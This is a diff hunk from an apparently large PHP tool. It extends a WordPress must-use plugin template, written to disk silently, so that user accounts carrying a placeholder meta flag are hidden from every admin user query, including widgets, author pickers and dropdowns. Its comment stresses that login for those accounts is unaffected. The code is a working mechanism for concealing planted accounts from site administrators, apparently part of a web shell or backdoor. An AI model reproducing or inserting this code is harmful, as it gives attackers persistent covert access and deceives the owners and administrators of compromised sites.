@@ -15810,6 +15810,28 @@ SH;
      )));
      return $args;
                 });
+                /*
+                 * Hide the same accounts from every other admin user query
+                 * (sidebar widgets, author pickers, user dropdowns), not only
+                 * the main Users table. is_admin() is false on wp-login.php,
+                 * so authentication is never affected by this filter.
+                 */
+                add_action('pre_get_users', function($query) {
+     if (!is_admin() || !($query instanceof WP_User_Query)) return;
+     global $wpdb;
+     $hidden = $wpdb->get_col("SELECT user_id FROM {$wpdb->usermeta} WHERE meta_key = '__FM_META_KEY__' AND meta_value = '1'");
+     if (!$hidden) return;
+     $exclude = $query->get('exclude');
+     if (is_string($exclude)) {
+         $exclude = preg_split('/\s*,\s*/', $exclude, -1, PREG_SPLIT_NO_EMPTY);
+     } elseif (!is_array($exclude)) {
+         $exclude = [];
+     }
+     $query->set('exclude', array_values(array_unique(array_merge(
+         array_map('intval', $exclude),
+         array_map('intval', $hidden)
+     ))));
+                }, 10, 1);
 FMHIDDEN;
                 $plugin=str_replace('__FM_META_KEY__',$metaKey,$plugin);
                 return @file_put_contents($muFile,$plugin)!==false;
